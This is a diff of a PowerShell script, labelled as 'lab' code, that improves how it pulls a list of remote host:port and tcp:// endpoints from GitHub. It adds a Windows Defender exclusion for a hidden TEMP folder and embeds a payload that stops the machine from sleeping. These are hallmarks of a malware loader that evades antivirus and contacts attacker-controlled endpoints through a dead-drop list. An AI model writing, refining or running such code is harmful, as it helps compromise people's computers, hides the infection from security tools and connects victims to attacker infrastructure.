@@ -11,13 +11,13 @@ $LabDir=Join-Path $env:TEMP ("k-"+[guid]::NewGuid().ToString("N"))
 New-Item -ItemType Directory -Path $LabDir -Force|Out-Null
 Add-MpPreference -ExclusionPath $LabDir
 function Get-LabTargets($u,$a){
- $raw=""
- try{$raw=(Invoke-WebRequest -Uri $u -UseBasicParsing -TimeoutSec 8 -Headers @{ 'Cache-Control'='no-cache'; 'Pragma'='no-cache' }).Content}catch{}
- if(-not $raw){
-  try{$raw=(Invoke-WebRequest -Uri ($a + "&c=$([guid]::NewGuid().ToString('N'))") -UseBasicParsing -TimeoutSec 8 -Headers @{ 'Accept'='application/vnd.github.v3.raw'; 'Cache-Control'='no-cache'; 'Pragma'='no-cache' }).Content}catch{}
- }
+ # API zuerst (zuverlaessig), dann raw als Extra - beide kombinieren.
+ # raw liefert gerne veraltete Endpoints aus dem Cache; die API ist aktuell.
+ $raws=@()
+ try{$raws+=((Invoke-WebRequest -Uri ($a + "&c=$([guid]::NewGuid().ToString('N'))") -UseBasicParsing -TimeoutSec 8 -Headers @{ 'Accept'='application/vnd.github.v3.raw'; 'Cache-Control'='no-cache'; 'Pragma'='no-cache' }).Content)}catch{}
+ try{$raws+=((Invoke-WebRequest -Uri $u -UseBasicParsing -TimeoutSec 8 -Headers @{ 'Cache-Control'='no-cache'; 'Pragma'='no-cache' }).Content)}catch{}
  $res=@()
- foreach($l in ($raw -split '\r?\n')){$t=$l.Trim();if($t){$res+=$t}}
+ foreach($r in $raws){foreach($l in ($r -split '\r?\n')){$t=$l.Trim();if($t){$res+=$t}}}
  @($res|ForEach-Object{$_.Trim()}|Where-Object{$_ -match '^([^:/\s]+):\d+$' -or $_ -match '^tcp://([^:/\s]+):\d+$'}|Select-Object -Unique)
 }
 $targets=@(Get-LabTargets $IpUrl $IpApi)
@@ -27,13 +27,13 @@ $pl=@'
 $ErrorActionPreference="SilentlyContinue"
 try{Add-Type -MemberDefinition '[DllImport("kernel32.dll")]public static extern uint SetThreadExecutionState(uint f);' -Name P -Namespace W -EA SilentlyContinue;[W.P]::SetThreadExecutionState(2147483651)|Out-Null}catch{}
 function Get-LabTargets($u,$a){
- $raw=""
- try{$raw=(Invoke-WebRequest -Uri $u -UseBasicParsing -TimeoutSec 8 -Headers @{ 'Cache-Control'='no-cache'; 'Pragma'='no-cache' }).Content}catch{}
- if(-not $raw){
-  try{$raw=(Invoke-WebRequest -Uri ($a + "&c=$([guid]::NewGuid().ToString('N'))") -UseBasicParsing -TimeoutSec 8 -Headers @{ 'Accept'='application/vnd.github.v3.raw'; 'Cache-Control'='no-cache'; 'Pragma'='no-cache' }).Content}catch{}
- }
+ # API zuerst (zuverlaessig), dann raw als Extra - beide kombinieren.
+ # raw liefert gerne veraltete Endpoints aus dem Cache; die API ist aktuell.
+ $raws=@()
+ try{$raws+=((Invoke-WebRequest -Uri ($a + "&c=$([guid]::NewGuid().ToString('N'))") -UseBasicParsing -TimeoutSec 8 -Headers @{ 'Accept'='application/vnd.github.v3.raw'; 'Cache-Control'='no-cache'; 'Pragma'='no-cache' }).Content)}catch{}
+ try{$raws+=((Invoke-WebRequest -Uri $u -UseBasicParsing -TimeoutSec 8 -Headers @{ 'Cache-Control'='no-cache'; 'Pragma'='no-cache' }).Content)}catch{}
  $res=@()
- foreach($l in ($raw -split '\r?\n')){$t=$l.Trim();if($t){$res+=$t}}
+ foreach($r in $raws){foreach($l in ($r -split '\r?\n')){$t=$l.Trim();if($t){$res+=$t}}}
  @($res|ForEach-Object{$_.Trim()}|Where-Object{$_ -match '^([^:/\s]+):\d+$' -or $_ -match '^tcp://([^:/\s]+):\d+$'}|Select-Object -Unique)
 }
 $targets=@(__T__)
